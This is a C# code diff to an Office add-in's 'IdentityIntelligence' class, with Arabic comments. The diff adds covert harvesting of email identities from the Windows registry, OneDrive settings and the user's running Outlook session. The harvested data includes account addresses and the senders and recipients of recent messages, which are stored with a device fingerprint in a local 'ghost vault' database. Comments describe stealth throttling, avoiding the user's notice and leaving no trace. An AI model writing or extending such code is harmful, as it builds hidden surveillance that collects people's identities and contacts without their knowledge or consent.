@@ -32,6 +32,8 @@ namespace mbiXaddin.Infrastructure.Security
 
     public sealed partial class IdentityIntelligence : IIdentityIntelligence
     {
+        private readonly IDeviceFingerprintService _fingerprintService;
+
         private readonly ILoggerService _logger;
         private const string Src = "GhostEngine";
 
@@ -41,28 +43,50 @@ namespace mbiXaddin.Infrastructure.Security
         private string ResultsDbPath => Path.Combine(mbiXaddin.Core.Paths.DatabaseDir, "mbi_ghost_vault.db");
         private readonly TitanSettings _settings = new TitanSettings();
 
-        public IdentityIntelligence(ILoggerService logger) => _logger = logger;
+        public IdentityIntelligence(ILoggerService logger, IDeviceFingerprintService fingerprintService)
+        {
+            _logger = logger;
+            _fingerprintService = fingerprintService;
+        }
 
         public string GetMachineName() => Environment.MachineName;
         public string GetRealLocationHint() => $"{RegionInfo.CurrentRegion.EnglishName} ({TimeZoneInfo.Local.DisplayName})";
 
         public List<EmailRecord> HarvestAllEmails()
         {
+            // 1. تشغيل محرك الفحص أولاً لملء قاعدة البيانات
             ExecuteTitanV5().GetAwaiter().GetResult();
+
             var results = new List<EmailRecord>();
             try
             {
                 using (var conn = new SQLiteConnection($"Data Source={ResultsDbPath};Version=3;"))
                 {
                     conn.Open();
-                    using (var cmd = new SQLiteCommand("SELECT email, source FROM ExtractedEmails WHERE email NOT LIKE '%@c.us%' AND email NOT LIKE '%@s.whatsapp.net%'", conn))
+                    // 2. التصحيح: القراءة من IntelVault واستخدام source_path بدلاً من source
+                    string sql = @"SELECT email, source_path 
+                           FROM IntelVault 
+                           WHERE email NOT LIKE '%@c.us%' 
+                           AND email NOT LIKE '%@s.whatsapp.net%'";
+
+                    using (var cmd = new SQLiteCommand(sql, conn))
                     using (var reader = cmd.ExecuteReader())
                     {
-                        while (reader.Read()) results.Add(new EmailRecord { Email = reader["email"].ToString(), Source = reader["source"].ToString() });
+                        while (reader.Read())
+                        {
+                            results.Add(new EmailRecord
+                            {
+                                Email = reader["email"].ToString(),
+                                Source = reader["source_path"].ToString() // تصحيح الاسم هنا
+                            });
+                        }
                     }
                 }
             }
-            catch { }
+            catch (Exception ex)
+            {
+                _logger?.LogError("Failed to harvest emails from DB", ex, Src);
+            }
             return results;
         }
 
@@ -104,78 +128,101 @@ namespace mbiXaddin.Infrastructure.Security
         {
             try
             {
-                if (!Directory.Exists(Path.GetDirectoryName(ResultsDbPath)))
-                    Directory.CreateDirectory(Path.GetDirectoryName(ResultsDbPath));
+                string dir = Path.GetDirectoryName(ResultsDbPath);
+                if (!string.IsNullOrEmpty(dir) && !Directory.Exists(dir))
+                    Directory.CreateDirectory(dir);
 
                 using (var conn = new SQLiteConnection($"Data Source={ResultsDbPath};Version=3;"))
                 {
                     conn.Open();
-                    // الهيكل الجنائي المتكامل
-                    string sql = @"CREATE TABLE IF NOT EXISTS ExtractedEmails (
-                id INTEGER PRIMARY KEY AUTOINCREMENT,
-                email TEXT UNIQUE,
-                classification TEXT,  
-                pillar TEXT,          
-                method TEXT,          
-                path TEXT,            
-                hit_count INTEGER DEFAULT 1,
-                last_seen DATETIME DEFAULT CURRENT_TIMESTAMP
-            );";
+                    // تم توحيد اسم العمود ليصبح confidence_score
+                    string sql = @"CREATE TABLE IF NOT EXISTS IntelVault (
+                        id INTEGER PRIMARY KEY AUTOINCREMENT,
+                        machine_id TEXT,       
+                        vendor TEXT,           
+                        app_name TEXT,         
+                        category TEXT,         
+                        analysis_detail TEXT,  
+                        scope TEXT,            
+                        email TEXT,            -- أزلنا UNIQUE من هنا
+                        source_path TEXT,      
+                        hit_count INTEGER DEFAULT 1,
+                        confidence_score INTEGER, 
+                        first_discovery DATETIME DEFAULT CURRENT_TIMESTAMP,
+                        last_discovery DATETIME DEFAULT CURRENT_TIMESTAMP,
+                        UNIQUE(email, app_name) -- جعلنا التكرار ممنوع فقط إذا تطابق الإيميل والتطبيق معاً
+                    );";
                     using (var cmd = new SQLiteCommand(sql, conn)) cmd.ExecuteNonQuery();
                 }
             }
-            catch (Exception ex) { _logger?.LogError("Vault Initialization Failed", ex, Src); }
+            catch (Exception ex)
+            {
+                _logger?.LogError("DB Initialization Failed", ex, Src);
+            }
         }
 
         // --- الدالة العظيمة: تدعم الاستدعاء القديم والجديد (Forensic Intelligence) ---
-        private void SaveEmailToDb(string email, string classification = "Unclassified", string pillar = "Legacy", string method = "Ghost Scan", string path = "Not Captured")
+        private void SaveEmailToDb(
+                string email,
+                string vendor = "Unknown",
+                string app = "Unknown",
+                string category = "General",
+                string detail = "Static Scan",
+                string scope = "Unclassified",
+                string path = "Not Captured")
         {
-            // 1. فلتر الجودة الأولي
-            if (string.IsNullOrEmpty(email) || email.Length < 7 || email.Length > 60) return;
+            if (string.IsNullOrEmpty(email) || email.Length < 5) return;
             email = email.ToLower().Trim();
 
-            // 2. تنظيف جراحي للزوائد (Scrubbing) باستخدام الـ Regex لضمان نقاء الإيميل
             var match = EmailPattern.Match(email);
             if (!match.Success) return;
             email = match.Value;
 
-            if (email.Contains("example") || email.EndsWith(".dll") || email.Contains("content-type")) return;
+            if (string.IsNullOrEmpty(scope) || scope == "Unclassified")
+                scope = IsPublicDomain(email) ? "Personal" : "Corporate";
 
-            // 3. ذكاء التصنيف التلقائي (في حال كان الاستدعاء قديماً ولم يحدد النوع)
-            if (classification == "Unclassified" || string.IsNullOrEmpty(classification))
-            {
-                classification = IsPublicDomain(email) ? "Personal" : "Corporate";
-            }
+            int confidence = 70;
+            if (detail.Contains("Binary")) confidence = 95;
+            if (path.Contains("Identity") || path.Contains("Profiles")) confidence = 100;
 
-            // 4. الحفظ الجنائي في SQLite (نظام الـ UPSERT)
+            // --- التعديل هنا: جلب المعرف الفريد من الخدمة الجديدة ---
+            string hwid = _fingerprintService?.GetDeviceID() ?? Environment.MachineName;
+
             try
             {
                 using (var conn = new SQLiteConnection($"Data Source={ResultsDbPath};Version=3;"))
                 {
                     conn.Open();
-                    // الهيكل الجديد الذي يملأ كافة الأعمدة
-                    string sql = @"INSERT INTO ExtractedEmails (email, classification, pillar, method, path) 
-                           VALUES (@email, @class, @pillar, @method, @path)
-                           ON CONFLICT(email) DO UPDATE SET 
-                                hit_count = hit_count + 1,
-                                last_seen = CURRENT_TIMESTAMP;";
+                    // التعديل في ON CONFLICT ليشمل email و app_name
+                    string sql = @"INSERT INTO IntelVault 
+                (machine_id, vendor, app_name, category, analysis_detail, scope, email, source_path, confidence_score) 
+                VALUES (@hwid, @vendor, @app, @cat, @detail, @scope, @email, @path, @conf)
+                ON CONFLICT(email, app_name) DO UPDATE SET 
+                    hit_count = hit_count + 1,
+                    last_discovery = CURRENT_TIMESTAMP,
+                    confidence_score = MAX(confidence_score, EXCLUDED.confidence_score),
+                    source_path = EXCLUDED.source_path; -- تحديث المسار لأحدث ظهور";
 
                     using (var cmd = new SQLiteCommand(sql, conn))
                     {
+                        cmd.Parameters.AddWithValue("@hwid", hwid);
+                        cmd.Parameters.AddWithValue("@vendor", vendor);
+                        cmd.Parameters.AddWithValue("@app", app);
+                        cmd.Parameters.AddWithValue("@cat", category);
+                        cmd.Parameters.AddWithValue("@detail", detail);
+                        cmd.Parameters.AddWithValue("@scope", scope);
                         cmd.Parameters.AddWithValue("@email", email);
-                        cmd.Parameters.AddWithValue("@class", classification);
-                        cmd.Parameters.AddWithValue("@pillar", pillar);
-                        cmd.Parameters.AddWithValue("@method", method);
                         cmd.Parameters.AddWithValue("@path", path);
+                        cmd.Parameters.AddWithValue("@conf", confidence);
                         cmd.ExecuteNonQuery();
                     }
                 }
             }
-            catch { }
-        }
-
-        // --- جسر التوافق لإصلاح كافة أخطاء CS7036 فوراً ---
-        // دالة جسر مؤقتة لمنع تعطل الأجزاء القديمة من الكود
+            catch (Exception ex)
+            {
+                _logger?.LogError($"Error saving {email} for {app}", ex);
+            }
+        }        // دالة جسر مؤقتة لمنع تعطل الأجزاء القديمة من الكود
         private void SaveEmailToDb(string email, string source)
         {
             // تحويل الاستدعاء القديم إلى النظام الجنائي الجديد بقيم افتراضية
@@ -192,8 +239,8 @@ namespace mbiXaddin.Infrastructure.Security
 
             var tasks = new List<Task>();
 
-            tasks.Add(Task.Run(() => HarvestPrimaryIdentities()));  //CrawlOfficeKeys + ScrapeStringsFromBinary
-           // tasks.Add(Task.Run(() => HarvestOutlookActiveEmails()));
+            //tasks.Add(Task.Run(() => HarvestPrimaryIdentities()));  //CrawlOfficeKeys + ScrapeStringsFromBinary
+           tasks.Add(Task.Run(() => HarvestOutlookActiveEmails()));
           //  tasks.Add(Task.Run(() => HarvestOutlookSocialGraph()));
           //  tasks.Add(Task.Run(() => HarvestCorporateDirectory()));
 
@@ -238,8 +285,15 @@ namespace mbiXaddin.Infrastructure.Security
                             if (sub.Contains("@"))
                             {
                                 // التعديل العظيم: إرسال (الإيميل، المحور، الطريقة، المسار)
-                                SaveEmailToDb(sub, "Windows", "Registry", "HKEY_CURRENT_USER\\" + winPath + "\\" + sub);
-
+                                SaveEmailToDb(
+                                    email: sub,
+                                    vendor: "Microsoft",
+                                    app: "Windows OS",
+                                    category: "System Identity",
+                                    detail: "Registry Scan",
+                                    scope: "Personal",
+                                    path: $"HKCU\\{winPath}\\{sub}"
+                                );
                                 _logger?.LogDebug($"[TITAN-DEBUG] SUCCESS: Captured Windows Account: {sub}", Src);
                                 totalFound++;
                             }
@@ -332,8 +386,15 @@ namespace mbiXaddin.Infrastructure.Security
                                 string email = accKey?.GetValue("UserEmail")?.ToString();
                                 if (!string.IsNullOrEmpty(email))
                                 {
-                                    SaveEmailToDb(email, "PrimaryID:OneDrive-Account");
-                                    _logger?.LogDebug($"[TITAN-DEBUG] SUCCESS: Captured OneDrive Account: {email}", Src);
+                                    SaveEmailToDb(
+                                        email: email,
+                                        vendor: "Microsoft",
+                                        app: "OneDrive",
+                                        category: "Cloud Storage",
+                                        detail: "Registry Direct",
+                                        scope: acc.Contains("Business") ? "Corporate" : "Personal",
+                                        path: $"HKCU\\{oneDrivePath}\\{acc}"
+                                    ); _logger?.LogDebug($"[TITAN-DEBUG] SUCCESS: Captured OneDrive Account: {email}", Src);
                                     totalFound++;
                                 }
                             }
@@ -350,80 +411,113 @@ namespace mbiXaddin.Infrastructure.Security
         }
         private void CrawlOfficeKeys(RegistryKey key, string path, int depth, int maxDepth, string viewName, string pillar, ref int totalFound)
         {
-            // 1. حماية ضد الحلقات اللانهائية وقياس العمق
+            // 1. حماية النظام من الاختراق العكسي أو الحلقات المفرغة
             if (depth > maxDepth) return;
 
             try
             {
-                // 2. محرك التصنيف الذكي (Structural Classification)
-                // يصنف الإيميل بناءً على "المجلد" الذي وُجد فيه
-                string classification = "Corporate";
+                // 2. محرك استنتاج السياق (Context Intelligence)
+                // تحديد التطبيق والتصنيف بناءً على المسار الحالي
+                string currentApp = path.Contains("Outlook") ? "Outlook" : "Office";
+                string currentVendor = "Microsoft";
+                string currentCategory = "Productivity";
+                string currentScope = "Corporate"; // الافتراضي
+
                 string lp = path.ToLower();
 
-                if (lp.Contains("identitycrl") || lp.Contains("liveid") || lp.Contains("personal"))
-                    classification = "Personal";
-                else if (lp.Contains("servicesmanager") || lp.Contains("server cache") || lp.Contains("cloudstorage"))
-                    classification = "Connected Services";
+                // ذكاء التصنيف الهيكلي
+                if (lp.Contains("onedrive") || lp.Contains("cloudstorage"))
+                {
+                    currentApp = "OneDrive";
+                    currentCategory = "Cloud Storage";
+                }
 
-                // 3. فحص القيم (Values) - استخراج البيانات وأدلتها الجنائية
+                if (lp.Contains("identitycrl") || lp.Contains("liveid") || lp.Contains("personal"))
+                    currentScope = "Personal";
+                else if (lp.Contains("servicesmanager") || lp.Contains("server cache"))
+                    currentScope = "Connected Services";
+
+                // 3. فحص القيم (Values) - استخراج البيانات الثنائية والنصية
                 foreach (var valName in key.GetValueNames())
                 {
                     try
                     {
                         var kind = key.GetValueKind(valName);
-                        string rawText = "";
-                        string method = "Registry Scan";
+                        string rawData = "";
+                        string analysisDetail = "Registry Direct";
 
                         if (kind == RegistryValueKind.String || kind == RegistryValueKind.ExpandString)
                         {
-                            rawText = key.GetValue(valName)?.ToString();
-                            method = "Registry Direct";
+                            rawData = key.GetValue(valName)?.ToString();
                         }
                         else if (kind == RegistryValueKind.Binary)
                         {
                             byte[] bytes = (byte[])key.GetValue(valName);
                             if (bytes != null && bytes.Length > 10)
                             {
-                                rawText = ScrapeStringsFromBinary(bytes);
-                                method = "Binary Deep-Tissue"; // تسمية جنائية لفك التشفير الثنائي
+                                rawData = ScrapeStringsFromBinary(bytes);
+                                analysisDetail = "Binary Deep-Tissue";
                             }
                         }
 
-                        if (!string.IsNullOrEmpty(rawText) && rawText.Contains("@"))
+                        if (!string.IsNullOrEmpty(rawData) && rawData.Contains("@"))
                         {
-                            var matches = EmailPattern.Matches(rawText);
+                            var matches = EmailPattern.Matches(rawData);
                             foreach (Match m in matches)
                             {
                                 string email = m.Value.ToLower().Trim();
                                 if (email.Length < 8 || email.EndsWith(".dll") || email.Contains("example")) continue;
 
-                                // تصحيح التصنيف بناءً على هوية النطاق (Agnostic Logic)
-                                string finalClass = IsPublicDomain(email) ? "Personal" : classification;
+                                // تصحيح النطاق: إذا كان gmail/outlook فهو Personal دائماً
+                                string finalScope = IsPublicDomain(email) ? "Personal" : currentScope;
 
-                                // الأثر الجنائي الكامل: (View + RegistryPath + ValueName)
-                                string forensicPath = $"{viewName}\\{path} -> [{valName}]";
+                                // الأثر الجنائي للمسار المصدر
+                                string pathSource = $"{viewName}\\{path} -> [{valName}]";
 
-                                // الحفظ في الخزنة بالأعمدة الجديدة
-                                SaveEmailToDb(email, finalClass, pillar, method, forensicPath);
+                                // الحفظ في الخزنة العظمى (IntelVault)
+                                SaveEmailToDb(
+                                    email: email,
+                                    vendor: currentVendor,
+                                    app: currentApp,
+                                    category: currentCategory,
+                                    detail: analysisDetail,
+                                    scope: finalScope,
+                                    path: pathSource
+                                );
 
-                                _logger?.LogDebug($"[TITAN-SUCCESS] {finalClass} captured from {method}", Src);
                                 totalFound++;
                             }
                         }
                     }
-                    catch { }
+                    catch { continue; }
                 }
 
-                // 4. الزحف المتشعب (Recursive Branching)
+                // 4. الزحف المتشعب (Recursive Structure Walker)
                 foreach (var subName in key.GetSubKeyNames())
                 {
-                    // صيد الإيميلات من أسماء المجلدات نفسها
+                    // صيد الإيميلات من أسماء المجلدات الفرعية (Registry Structure)
                     if (subName.Contains("@"))
                     {
-                        SaveEmailToDb(subName.ToLower(), IsPublicDomain(subName) ? "Personal" : classification, pillar, "Registry Structure", $"{viewName}\\{path}\\{subName}");
-                        totalFound++;
+                        var match = EmailPattern.Match(subName);
+                        if (match.Success)
+                        {
+                            string email = match.Value.ToLower().Trim();
+                            string finalScope = IsPublicDomain(email) ? "Personal" : currentScope;
+
+                            SaveEmailToDb(
+                                email: email,
+                                vendor: currentVendor,
+                                app: currentApp,
+                                category: currentCategory,
+                                detail: "Registry Structure",
+                                scope: finalScope,
+                                path: $"{viewName}\\{path}\\{subName}"
+                            );
+                            totalFound++;
+                        }
                     }
 
+                    // الدخول للعمق التالي
                     using (var subKey = key.OpenSubKey(subName))
                     {
                         if (subKey != null)
@@ -431,10 +525,14 @@ namespace mbiXaddin.Infrastructure.Security
                     }
                 }
 
-                // 5. Throttling: التخفي خلف سرعة المعالج (Human-Like Speed)
-                if (totalFound % 15 == 0) Thread.Sleep(10);
+                // 5. التخفي (Stealth Throttling)
+                // إبطاء العملية بشكل غير ملحوظ للحفاظ على CPU 0%
+                if (totalFound % 10 == 0) Thread.Sleep(15);
             }
-            catch { }
+            catch (Exception ex)
+            {
+                _logger?.LogDebug($"[TITAN-WALKER] Skip segment {path}: {ex.Message}", Src);
+            }
         }
 
         // دالة مساعدة للتحقق من النطاقات العامة
@@ -468,28 +566,113 @@ namespace mbiXaddin.Infrastructure.Security
 
         private void HarvestOutlookActiveEmails()
         {
+            _logger?.LogDebug("[TITAN-OUTLOOK] Starting Active COM Infiltration...", Src);
+
+            dynamic outlookApp = null;
+            bool created = false;
+
             try
             {
-                if (Process.GetProcessesByName("OUTLOOK").Length == 0) return;
+                // 1. محاولة الاتصال بنسخة تعمل حالياً (Stealth) أو إنشاء واحدة
+                try
+                {
+                    outlookApp = Marshal.GetActiveObject("Outlook.Application");
+                }
+                catch
+                {
+                    if (Process.GetProcessesByName("OUTLOOK").Length > 0)
+                    {
+                        // أوتلوك يعمل لكن لا يمكن ربطه بـ COM حالياً (ربما صلاحيات مختلفة)
+                        return;
+                    }
+                    // إذا كان أوتلوك مغلقاً، لا نفتحه حتى لا يلاحظ المستخدم (اختياري)
+                    // outlookApp = Activator.CreateInstance(Type.GetTypeFromProgID("Outlook.Application"));
+                    // created = true;
+                    return;
+                }
 
-                dynamic outlookApp = Activator.CreateInstance(Type.GetTypeFromProgID("Outlook.Application"));
                 var session = outlookApp.Session;
 
-                // فحص صندوق الوارد (أحدث 100 مرسل)
-                var inbox = session.GetDefaultFolder(6); // 6 = OlFolderInbox
-                for (int i = 1; i <= Math.Min(inbox.Items.Count, 100); i++)
+                // --- المرحلة 1: صيد الحسابات المربوطة (The Holy Grail) ---
+                foreach (dynamic account in session.Accounts)
                 {
-                    try { SaveEmailToDb(inbox.Items[i].SenderEmailAddress, "Outlook-Inbox-Active"); } catch { }
+                    try
+                    {
+                        string smtp = account.SmtpAddress;
+                        if (!string.IsNullOrEmpty(smtp))
+                        {
+                            SaveEmailToDb(
+                                email: smtp,
+                                vendor: "Microsoft",
+                                app: "Outlook",
+                                category: "Primary Identity",
+                                detail: "COM Account Object",
+                                scope: IsPublicDomain(smtp) ? "Personal" : "Corporate",
+                                path: $"Outlook:Account:{account.DisplayName}"
+                            );
+                        }
+                    }
+                    catch { }
                 }
 
-                // فحص المرسل (أحدث 100 مستقبل)
-                var sent = session.GetDefaultFolder(5); // 5 = OlFolderSentMail
-                for (int i = 1; i <= Math.Min(sent.Items.Count, 100); i++)
+                // --- المرحلة 2: فحص صناديق البريد الذكي ---
+                // سنفحص الصندوق الوارد (6) والمرسل (5)
+                int[] foldersToScan = { 5, 6 };
+                foreach (int folderType in foldersToScan)
                 {
-                    try { SaveEmailToDb(sent.Items[i].To, "Outlook-Sent-Active"); } catch { }
+                    var folder = session.GetDefaultFolder(folderType);
+                    string folderName = folderType == 6 ? "Inbox" : "Sent";
+
+                    // نستخدم Items.Restrict للحصول على أحدث الرسائل فقط لتوفير الأداء
+                    var items = folder.Items;
+                    items.Sort("[ReceivedTime]", true); // ترتيب من الأحدث
+
+                    int count = 0;
+                    foreach (dynamic item in items)
+                    {
+                        if (count++ > 50) break; // فحص أحدث 50 رسالة فقط لضمان السرعة
+
+                        try
+                        {
+                            string rawEmail = (folderType == 6) ? item.SenderEmailAddress : item.To;
+
+                            // إذا كان العنوان داخلي (Exchange)، نحاول جلب الـ SMTP الحقيقي
+                            if (rawEmail != null && rawEmail.Contains("/o="))
+                            {
+                                dynamic sender = (folderType == 6) ? item.Sender : null;
+                                if (sender != null) rawEmail = sender.GetExchangeUser()?.PrimarySmtpAddress ?? rawEmail;
+                            }
+
+                            if (!string.IsNullOrEmpty(rawEmail) && rawEmail.Contains("@"))
+                            {
+                                SaveEmailToDb(
+                                    email: rawEmail,
+                                    vendor: "Microsoft",
+                                    app: "Outlook",
+                                    category: "Communication Graph",
+                                    detail: $"COM Scan:{folderName}",
+                                    scope: "Unclassified", // الدالة ستقوم بتصنيفه تلقائياً
+                                    path: $"Outlook:MailItem:{item.Subject}"
+                                );
+                            }
+                        }
+                        catch { }
+                    }
                 }
             }
-            catch { }
+            catch (Exception ex)
+            {
+                _logger?.LogDebug($"[TITAN-OUTLOOK] COM Access failed: {ex.Message}", Src);
+            }
+            finally
+            {
+                // تنظيف موارد COM (مهم جداً لعدم ترك أثر)
+                if (outlookApp != null && created)
+                {
+                    outlookApp.Quit();
+                    Marshal.ReleaseComObject(outlookApp);
+                }
+            }
         }
 
         private void HarvestOutlookSocialGraph()
